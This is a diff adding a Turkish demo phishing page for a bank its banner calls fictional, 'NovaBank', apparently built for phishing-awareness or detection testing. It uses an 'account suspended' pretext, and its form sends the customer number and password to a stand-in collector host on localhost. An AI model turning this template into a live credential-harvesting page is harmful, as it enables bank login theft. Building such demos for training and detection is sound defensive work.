@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html lang="tr"><head><meta charset="utf-8"><title>NovaBank Internet Subesi - Giris</title>
+<link rel="stylesheet" href="demo.css"></head>
+<body><div class="wrap">
+<p class="banner">DEMO SAYFASI · Senaryo: marka taklidi + başka alan adına gönderen giriş formu. "NovaBank" kurgusal bir markadır; form işlevsizdir.</p>
+<div class="card">
+  <div class="brand">NovaBank</div>
+  <p>Hesabınız askıya alındı. Devam etmek için kimliğinizi doğrulayın.</p>
+  <form action="http://veri-toplayici.localhost:8099/kaydet" method="post">
+    <label>Müşteri numarası<input name="musteri" autocomplete="off"></label>
+    <label>Şifre<input name="sifre" type="password" autocomplete="off"></label>
+    <input type="hidden" name="k" value="1"><input type="hidden" name="z" value="2">
+    <button type="submit">Giriş</button>
+  </form>
+  <p><a href="#">Şifremi unuttum</a> · <a href="#">Yardım</a> · <a href="javascript:void(0)">Gizlilik</a> · <a href="#">Bireysel</a> · <a href="#">Kurumsal</a></p>
+  <p id="demo-note"></p>
+</div>
+</div><script src="demo.js"></script></body></html>
